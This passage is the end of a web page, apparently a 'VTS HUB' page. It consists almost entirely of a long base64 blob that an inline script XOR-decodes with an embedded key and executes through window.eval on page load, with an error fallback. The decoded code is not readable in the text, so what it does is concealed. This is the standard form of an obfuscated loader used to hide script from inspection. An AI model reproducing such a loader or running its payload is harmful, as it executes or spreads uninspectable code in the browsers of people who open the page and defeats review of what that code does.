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';var key=atob(K),bin=atob(D),u8=new Uint8Array(bin.length);for(var i=0;i<bin.length;i++)u8[i]=bin.charCodeAt(i)^key.charCodeAt(i%key.length);window.eval(new TextDecoder('utf-8').decode(u8));}catch(e){var er=document.getElementById('err');if(er){er.style.display='block';er.textContent='VTS HUB: '+e.message;}var ss=document.querySelectorAll('.scr'),i;for(i=0;i<ss.length;i++)ss[i].style.display='block';}
 </script>
 </body>
 </html>
